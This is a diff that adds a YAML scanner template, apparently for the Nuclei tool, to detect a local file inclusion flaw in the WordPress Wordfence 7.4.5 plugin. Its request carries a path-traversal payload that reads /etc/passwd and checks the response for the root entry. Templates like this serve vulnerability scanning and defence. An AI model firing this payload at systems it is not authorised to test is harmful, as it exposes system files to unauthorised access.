@@ -1,0 +1,28 @@
+id: wordpress-wordfence-lfi
+info:
+  name: WordPress Wordfence 7.4.5 - Local File Inclusion
+  severity: high
+  tags:
+  - wordpress
+  - wp-plugin
+  - lfi
+  - wordfence
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/wordfence/lib/wordfenceClass.php?file=/../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
